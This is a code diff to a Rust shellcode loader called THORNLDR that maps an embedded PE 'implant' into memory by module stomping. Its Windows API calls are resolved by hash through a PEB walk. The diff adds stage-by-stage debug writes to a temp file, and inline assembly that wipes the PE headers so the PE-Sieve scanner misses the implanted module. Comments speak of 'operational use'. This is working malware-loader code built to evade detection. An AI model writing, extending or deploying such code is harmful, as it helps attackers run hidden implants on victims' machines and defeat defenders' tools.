@@ -19,8 +19,10 @@ use crate::api_hash::{
     get_proc_by_hash,
     FnVirtualAlloc, FnVirtualProtect, FnLoadLibraryA,
     FnGetProcAddress, FnExitThread, FnTlsAlloc, FnTlsSetValue,
+    FnCreateFileA, FnWriteFile, FnCloseHandle,
     HASH_VIRTUAL_ALLOC, HASH_VIRTUAL_PROTECT, HASH_LOAD_LIBRARY_A,
     HASH_GET_PROC_ADDRESS, HASH_EXIT_THREAD, HASH_TLS_ALLOC, HASH_TLS_SET_VALUE,
+    HASH_CREATE_FILE_A, HASH_WRITE_FILE, HASH_CLOSE_HANDLE,
 };
 use crate::peb_walk::{find_kernel32, find_stomp_target};
 
@@ -101,9 +103,9 @@ unsafe fn find_rx_section_offset(module_base: *const u8) -> u32 {
     0
 }
 
-fn inject_shellcode(vp: FnVirtualProtect, size_of_image: usize) -> *mut u8 {
+fn inject_shellcode(vp: FnVirtualProtect, size_of_image: usize, self_addr: *const u8) -> *mut u8 {
 
-    let module_base = unsafe { find_stomp_target(size_of_image) };
+    let module_base = unsafe { find_stomp_target(size_of_image, self_addr) };
     if module_base.is_null() { 
         return core::ptr::null_mut(); 
     }
@@ -123,10 +125,53 @@ fn inject_shellcode(vp: FnVirtualProtect, size_of_image: usize) -> *mut u8 {
 
 }
 
+// ── Debug helper — writes a single stage-byte to a temp file ─────────────────
+//
+// Uses CREATE_ALWAYS so each call overwrites; the last byte on disk = last stage
+// reached before any crash.  All three fn ptrs are checked for null first so
+// this is a true no-op when the debug APIs couldn't be resolved.
+// REMOVE before operational use (writes to C:\Windows\Temp\thornldr_dbg.txt).
+unsafe fn debug_write(
+    cf: FnCreateFileA,
+    wf: FnWriteFile,
+    ch: FnCloseHandle,
+    stage: u8,
+) {
+    if (cf as usize) == 0 || (wf as usize) == 0 || (ch as usize) == 0 { return; }
+    const PATH: &[u8]             = b"C:\\Windows\\Temp\\thornldr_dbg.txt\0";
+    const GENERIC_WRITE: u32      = 0x4000_0000;
+    const FILE_SHARE_RW: u32      = 0x3;
+    const CREATE_ALWAYS: u32      = 2;
+    const FILE_ATTR_NORMAL: u32   = 0x80;
+    let hf = cf(
+        PATH.as_ptr(), GENERIC_WRITE, FILE_SHARE_RW,
+        core::ptr::null_mut(), CREATE_ALWAYS, FILE_ATTR_NORMAL,
+        core::ptr::null_mut(),
+    );
+    if hf as isize == -1 || hf.is_null() { return; }
+    let mut written: u32 = 0;
+    wf(hf, &stage as *const u8, 1, &mut written, core::ptr::null_mut());
+    ch(hf);
+}
+
 // ── Main loader function ──────────────────────────────────────────────────────
 
 #[no_mangle]
 pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
+    // ── Step 0: Earliest-possible debug marker ────────────────────────────────
+    // Resolve debug APIs directly before anything else so we can write stage
+    // 0x00 before the MZ check. If this file never appears, the thread never
+    // ran (process died before it was scheduled).
+    {
+        let k32_early = find_kernel32();
+        if !k32_early.is_null() {
+            let cf0 = core::mem::transmute::<_, FnCreateFileA>(get_proc_by_hash(k32_early, HASH_CREATE_FILE_A));
+            let wf0 = core::mem::transmute::<_, FnWriteFile   >(get_proc_by_hash(k32_early, HASH_WRITE_FILE));
+            let ch0 = core::mem::transmute::<_, FnCloseHandle >(get_proc_by_hash(k32_early, HASH_CLOSE_HANDLE));
+            debug_write(cf0, wf0, ch0, 0x00);
+        }
+    }
+
     // ── Step 1: Parse THORNLDR header ─────────────────────────────────────────
     // Header layout: magic[8] | pe_offset u32 | pe_size u32
     let pe_offset = (blob_base.add(8) as *const u32).read_unaligned() as usize;
@@ -146,11 +191,17 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
     let et  = core::mem::transmute::<_, FnExitThread    >(get_proc_by_hash(k32, HASH_EXIT_THREAD));
     let ta  = core::mem::transmute::<_, FnTlsAlloc      >(get_proc_by_hash(k32, HASH_TLS_ALLOC));
     let tsv = core::mem::transmute::<_, FnTlsSetValue   >(get_proc_by_hash(k32, HASH_TLS_SET_VALUE));
+    // Debug APIs — optional, loader continues even if null
+    let cf  = core::mem::transmute::<_, FnCreateFileA   >(get_proc_by_hash(k32, HASH_CREATE_FILE_A));
+    let wf  = core::mem::transmute::<_, FnWriteFile     >(get_proc_by_hash(k32, HASH_WRITE_FILE));
+    let ch  = core::mem::transmute::<_, FnCloseHandle   >(get_proc_by_hash(k32, HASH_CLOSE_HANDLE));
 
-    // Check all resolved (non-null = cast result non-zero)
+    // Check all required APIs resolved (non-null = cast result non-zero)
     if (va  as usize) == 0 || (vp  as usize) == 0 || (lla as usize) == 0
     || (gpa as usize) == 0 || (ta  as usize) == 0 || (tsv as usize) == 0
     { return; }
+
+    debug_write(cf, wf, ch, 0x01); // stage 1: k32 found, required APIs resolved
 
     // ── Step 3: Parse key PE fields ───────────────────────────────────────────
     let opt               = pe_opt(pe);
@@ -162,9 +213,11 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
     let first_section     = pe_first_section(pe);
 
     // ── Step 4: Allocate RW image region ──────────────────────────────────────
-    let alloc = inject_shellcode(vp, size_of_image);
+    let alloc = inject_shellcode(vp, size_of_image, blob_base);
     if alloc.is_null() { return; }
-    
+
+    debug_write(cf, wf, ch, 0x02); // stage 2: stomp target found, VirtualProtect'd RW
+
     // ── Step 5a: Copy PE headers ──────────────────────────────────────────────
     raw_copy(alloc, pe, size_of_headers);
 
@@ -187,17 +240,41 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
         i += 1;
     }
 
+    debug_write(cf, wf, ch, 0x03); // stage 3: headers + sections copied
+
     // ── Step 6: Apply base relocations ────────────────────────────────────────
     let delta = alloc as i64 - image_base_pref as i64;
     if delta != 0 {
         apply_relocations(alloc, opt, delta);
     }
 
+    debug_write(cf, wf, ch, 0x04); // stage 4: relocations applied
+
     // ── Step 7: Resolve imports ───────────────────────────────────────────────
     resolve_imports(alloc, opt, lla, gpa);
 
+    debug_write(cf, wf, ch, 0x05); // stage 5: imports resolved
+
     // ── Step 8: Set section permissions ──────────────────────────────────────
     set_section_permissions(alloc, first_section, num_sections, vp);
+
+    debug_write(cf, wf, ch, 0x06); // stage 6: section permissions set
+
+    // ── Wipe PE headers from stomped region ──────────────────────────────────
+    // Headers are no longer needed. Zeroing them removes the MZ/PE signature
+    // that PE-Sieve uses to detect implanted PE modules in the host DLL.
+    unsafe {
+        core::arch::asm!(
+            "xor eax, eax",
+            "rep stosb",
+            inout("rdi") alloc => _,
+            inout("rcx") size_of_headers => _,
+            out("eax") _,
+            options(nostack),
+        );
+    }
+
+    debug_write(cf, wf, ch, 0x07); // stage 7: PE headers wiped
 
     // ── Step 9: Initialise TLS, then run PE entry point in this thread ───────
     //
@@ -213,8 +290,12 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
     // new one) so TLS is already set up for the thread that runs the payload.
     init_tls(alloc, opt, va, ta, tsv);
 
+    debug_write(cf, wf, ch, 0x08); // stage 8: TLS initialised
+
     let oep: unsafe extern "system" fn(*mut u8) -> u32 =
         core::mem::transmute(alloc.add(entry_rva));
+
+    debug_write(cf, wf, ch, 0x09); // stage 9: about to call OEP (implant entry point)
 
     oep(core::ptr::null_mut());
 
